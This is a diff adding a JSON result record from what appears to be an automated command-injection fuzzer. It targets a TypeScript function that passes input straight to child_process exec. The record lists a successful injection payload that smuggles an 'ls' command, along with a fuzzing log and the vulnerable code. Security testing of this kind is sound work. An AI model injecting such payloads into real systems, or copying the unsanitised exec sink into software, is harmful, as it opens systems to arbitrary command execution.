@@ -1,0 +1,31 @@
+{
+  "status": "SUCCESS",
+  "successful_payload": "`\"; ls #`",
+  "attempts": [
+    {
+      "payload": "`\"; ls #`",
+      "timestamp": "2025-10-11T21:20:18.770186",
+      "is_successful": true,
+      "execution_log": "\nFuzzing completed!\nTotal executions: 1\nUnique crashes: 0\nCurrent cov    : 100.00%\nMax coverage   : 100.00%\n[INFO] - 발견된 JavaScript 파일: 1개\n  - P_TARGET/P_sink_30064771087.js\n\n대화형 퍼징 시작: P_TARGET/P_sink_30064771087.js\nCtrl+C로 종료할 수 있습니다.\n",
+      "analysis_reason": "Execution successful with no stderr and no new crashes.",
+      "simulated_code": "function f2(data: string) {\n  sink2(data);\n}\nfunction f1(data: string) {\n  sink(data);\n}\nfunction sink(data: string) {\n  exec(data);\n}\n// Sink Line\nexec(\"; ls #\");"
+    }
+  ],
+  "vulnerability_context": {
+    "project": "sink",
+    "language": "typescript",
+    "file_path": "sink.ts",
+    "function_name": "f1",
+    "sink": "exec",
+    "sink_id": "30064771087",
+    "known_weakness": [
+      "Command Injection"
+    ],
+    "code_context": {
+      "before": ":program\nfunction f2(data: string) {\n  sink2(data);\n}\n:program\nfunction f1(data: string) {\n  sink(data);\n}\nfunction sink(data: string) {\n  exec(data);\n}",
+      "sinkLine": "exec(data)",
+      "after": "",
+      "pseudocode": "const { exec } = require('child_process');\n\nfunction f1(data) {\n  sink(data);\n}\n\nfunction sink(data) {\n  exec(data);\n}\n\nfunction f2(data) {\n  sink2(data);\n}\n\nfunction sink2(data) { /* Do nothing */ }\n\nmodule.exports = { f1, f2, sink, sink2 };"
+    }
+  }
+}
